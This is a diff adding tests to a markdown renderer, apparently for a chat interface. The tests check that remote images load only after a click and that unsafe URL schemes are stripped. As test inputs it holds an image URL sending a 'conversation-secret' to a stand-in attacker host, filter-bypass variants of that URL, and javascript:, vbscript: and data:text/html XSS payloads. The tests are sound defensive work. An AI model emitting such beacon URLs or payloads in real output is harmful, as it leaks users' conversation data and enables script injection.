@@ -338,3 +338,104 @@ describe('inline code block langtag', () => {
     expect(code!.className).toContain(`language-${langtag}`);
   });
 });
+
+describe('remote images', () => {
+  const remote = 'https://attacker.example/p.png?d=conversation-secret';
+
+  it('renders a remote image as a placeholder that carries no src', () => {
+    const div = parse(`![chart](${remote})`);
+
+    // No <img> at all: the browser makes no request, so the URL cannot beacon.
+    expect(div.querySelector('img')).toBeNull();
+    const placeholder = div.querySelector('button.remote-image-placeholder');
+    expect(placeholder).not.toBeNull();
+    expect(placeholder).toHaveAttribute('data-remote-src', remote);
+    expect(placeholder).toHaveTextContent('attacker.example');
+  });
+
+  it('loads the remote image only after a click', () => {
+    const div = parse(`![chart](${remote})`);
+    div.querySelector<HTMLButtonElement>('button.remote-image-placeholder')!.click();
+
+    const img = div.querySelector('img');
+    expect(img).not.toBeNull();
+    expect(img).toHaveAttribute('src', remote);
+    expect(div.querySelector('.remote-image-placeholder')).toBeNull();
+  });
+
+  it('treats a backslash scheme-relative URL as remote', () => {
+    // Browsers read `\\attacker.example/x.png` as `//attacker.example/x.png`.
+    const div = parse('![chart](\\\\attacker.example/p.png?d=secret)');
+
+    expect(div.querySelector('img')).toBeNull();
+    expect(div.querySelector('button.remote-image-placeholder')).not.toBeNull();
+  });
+
+  it('treats a URL behind a leading control character as remote', () => {
+    // The browser strips it and fetches `//attacker.example/...`.
+    const div = parse('![chart](\x01//attacker.example/p.png?d=secret)');
+
+    expect(div.querySelector('img')).toBeNull();
+    expect(div.querySelector('button.remote-image-placeholder')).not.toBeNull();
+  });
+
+  it('does not follow a surrounding link when the placeholder is clicked', () => {
+    const div = parse(`[![chart](${remote})](https://other.example/page)`);
+    const click = new MouseEvent('click', { bubbles: true, cancelable: true });
+    div.querySelector('button.remote-image-placeholder')!.dispatchEvent(click);
+
+    expect(click.defaultPrevented).toBe(true);
+    expect(div.querySelector('a img')).toHaveAttribute('src', remote);
+  });
+
+  it('renders same-origin images directly', () => {
+    const src = '/api/v2/conversations/abc/files/chart.png';
+    const div = parse(`![chart](${src})`);
+
+    expect(div.querySelector('button.remote-image-placeholder')).toBeNull();
+    expect(div.querySelector('img')).toHaveAttribute('src', src);
+  });
+});
+
+describe('link and image URL schemes (#5145)', () => {
+  it.each([
+    'javascript:alert(document.domain',
+    'JavaScript:alert(1',
+    ' java\tscript:alert(1',
+    'vbscript:msgbox(1',
+    'data:text/html,<script>alert(1</script>',
+  ])('drops unsafe link href %p but keeps the link text', (url) => {
+    for (const streaming of [false, true]) {
+      const div = parse(`[click](${url})`, streaming);
+      const link = div.querySelector('a');
+      expect(link).not.toBeNull();
+      expect(link).toHaveTextContent('click');
+      expect(link?.hasAttribute('href')).toBe(false);
+    }
+  });
+
+  it('drops javascript: image src', () => {
+    const img = parse('![x](javascript:alert(1)').querySelector('img');
+    expect(img).not.toBeNull();
+    expect(img?.hasAttribute('src')).toBe(false);
+  });
+
+  it.each([
+    'https://example.com/a',
+    'http://example.com',
+    '/relative/path',
+    '#anchor',
+    'mailto:a@b.c',
+  ])('keeps safe link href %p', (url) => {
+    const link = parse(`[ok](${url})`).querySelector('a');
+    expect(link?.getAttribute('href')).toBe(url);
+    expect(link?.getAttribute('target')).toBe('_blank');
+  });
+
+  it('keeps relative and data: image src', () => {
+    expect(parse('![x](/x.png)').querySelector('img')?.getAttribute('src')).toBe('/x.png');
+    expect(
+      parse('![x](data:image/png;base64,AAAA)').querySelector('img')?.getAttribute('src')
+    ).toBe('data:image/png;base64,AAAA');
+  });
+});
